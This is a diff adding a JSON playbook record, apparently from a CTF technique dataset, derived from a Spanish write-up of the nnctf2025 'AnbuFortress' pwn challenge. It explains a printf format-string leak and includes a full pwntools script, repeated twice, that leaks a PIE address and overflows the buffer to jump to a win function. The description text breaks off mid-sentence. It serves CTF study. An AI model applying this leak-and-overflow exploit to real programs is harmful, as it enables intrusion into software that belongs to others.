@@ -1,0 +1,159 @@
+{
+  "id": "caliphalhounds-nnctf2025-writeups-bcb8c8dca7b8",
+  "technique_id": "TECH-50DBDF7114F9A5AE",
+  "name": "AnbuFortress",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Debido a los múltiples ataques que hemos recibido el Hokage ha decidido crear nuestro propio sistema de comunicaciones encriptado. No olvide mandarnos su identificador para tenerle en cuenta y no crea que le daremos la clave fácilmente.",
+  "concept": "Debido a los múltiples ataques que hemos recibido el Hokage ha decidido crear nuestro propio sistema de comunicaciones encriptado. No olvide mandarnos su identificador para tenerle en cuenta y no crea que le daremos la clave fácilmente.",
+  "objective": "Reproduce the documented solution for AnbuFortress and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Archivos",
+    "Resolución"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "nnctf{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "CaliphalHounds/nnctf2025_writeups",
+    "url": "https://github.com/CaliphalHounds/nnctf2025_writeups/blob/6f2fa1b03ad0ec1435a360f9c5004e0ca3cab692/pwn/AnbuFortress/solver/writeup.md",
+    "author": "CaliphalHounds",
+    "license": "not stated",
+    "path": "pwn/AnbuFortress/solver/writeup.md",
+    "commit": "6f2fa1b03ad0ec1435a360f9c5004e0ca3cab692",
+    "retrieved_at": "2026-11-27T10:22:28.429193+00:00",
+    "content_sha256": "c112cdaf5163885665163a1ea675815552099354f278dde1990218950f0d1baa",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "385ef5317702f3506c97c26515d85c80abae88d293fbfffab65945dc36af3cc3",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/CaliphalHounds/nnctf2025_writeups/blob/6f2fa1b03ad0ec1435a360f9c5004e0ca3cab692/pwn/AnbuFortress/solver/writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CaliphalHounds/nnctf2025_writeups/blob/6f2fa1b03ad0ec1435a360f9c5004e0ca3cab692/pwn/AnbuFortress/solver/writeup.md"
+  ],
+  "source_repository": "CaliphalHounds/nnctf2025_writeups",
+  "author": "CaliphalHounds",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:22:28.429238+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "AnbuFortress",
+      "buffer_overflow",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "archivos",
+      "phase": "analysis",
+      "title": "Archivos",
+      "action": "Anbu_Fortress",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Binario ELF",
+      "next_step": "Resolución",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "resoluci-n",
+      "phase": "exploitation",
+      "title": "Resolución",
+      "action": "Al analizar el binario en Ghidra observamos que, tras mostrar el banner, main invoca una función info_leak vulnerable a format string. El problema radica en un printf (línea 15) donde se imprime el buffer directamente, sin especificar una cadena de formato. Esta omisión permite al atacante suministrar especificadores como %p, %lx, etc., provocando filtraciones del stack en tiempo de ejecución y exponiendo direcciones o datos internos del proceso (direcciones de funciones), información que puede",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport re\n\nbinary = \"./Anbu_Fortress\"\npadding = 88\nmain_offset = 0x1752   \nret = 0x0000000000001016\n\np = process(binary)\ngdb.attach(p, gdbscript=f'''\nb *main\nc\n''')\n\nmain = 0x555555555752\nwin = 0x555555555209\noffset = win - main\nprint(f\"Este es el offset {hex(offset)}\")\n\np.sendlineafter(b\"Introduzca su identificador: \", b\"%57$p\")\n\noutput  = p.recvuntil(b\"ero\", timeout=2).decode(errors=\"ignore\")\noutput += p.recvline(timeout=2).decode(errors=\"ignore\")\nprint(f\"[DEBUG] Output recibido:\\n{output}\")\n\npie_base = 0\n\nm = re.search(r\"0x[0-9a-fA-F]+\", output)\nif m:\n    leak = int(m.group(0), 16)\n    print(f\"[+] Leak guardado: {hex(leak)}\")\n\n    pie_base = leak - main_offset\n    print(f\"[+] Base del PIE: {hex(pie_base)}\")\n\n    win_addr = leak + offset\n    print(f\"[+] Dirección win: {hex(win_addr)}\")\nelse:\n    print(\"[-] No se encontró leak\")\n    win_addr = 0\n\nnew_ret = pie_base + ret\nprint(f\"Este es el nuevo ret_ {hex(new_ret)}\")\n\npayload = b\"A\" * padding + p64(new_ret) +  p64(win_addr)\n\nprint(f\"[DEBUG] Payload length: {len(payload)}\")\n\np.sendline(payload)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "archivos",
+      "phase": "analysis",
+      "title": "Archivos",
+      "action": "Anbu_Fortress",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Binario ELF",
+      "next_step": "Resolución",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "resoluci-n",
+      "phase": "exploitation",
+      "title": "Resolución",
+      "action": "Al analizar el binario en Ghidra observamos que, tras mostrar el banner, main invoca una función info_leak vulnerable a format string. El problema radica en un printf (línea 15) donde se imprime el buffer directamente, sin especificar una cadena de formato. Esta omisión permite al atacante suministrar especificadores como %p, %lx, etc., provocando filtraciones del stack en tiempo de ejecución y exponiendo direcciones o datos internos del proceso (direcciones de funciones), información que puede",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport re\n\nbinary = \"./Anbu_Fortress\"\npadding = 88\nmain_offset = 0x1752   \nret = 0x0000000000001016\n\np = process(binary)\ngdb.attach(p, gdbscript=f'''\nb *main\nc\n''')\n\nmain = 0x555555555752\nwin = 0x555555555209\noffset = win - main\nprint(f\"Este es el offset {hex(offset)}\")\n\np.sendlineafter(b\"Introduzca su identificador: \", b\"%57$p\")\n\noutput  = p.recvuntil(b\"ero\", timeout=2).decode(errors=\"ignore\")\noutput += p.recvline(timeout=2).decode(errors=\"ignore\")\nprint(f\"[DEBUG] Output recibido:\\n{output}\")\n\npie_base = 0\n\nm = re.search(r\"0x[0-9a-fA-F]+\", output)\nif m:\n    leak = int(m.group(0), 16)\n    print(f\"[+] Leak guardado: {hex(leak)}\")\n\n    pie_base = leak - main_offset\n    print(f\"[+] Base del PIE: {hex(pie_base)}\")\n\n    win_addr = leak + offset\n    print(f\"[+] Dirección win: {hex(win_addr)}\")\nelse:\n    print(\"[-] No se encontró leak\")\n    win_addr = 0\n\nnew_ret = pie_base + ret\nprint(f\"Este es el nuevo ret_ {hex(new_ret)}\")\n\npayload = b\"A\" * padding + p64(new_ret) +  p64(win_addr)\n\nprint(f\"[DEBUG] Payload length: {len(payload)}\")\n\np.sendline(payload)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:22:29.631820+00:00",
+  "updated_at": "2026-11-27T10:22:29.631834+00:00"
+}
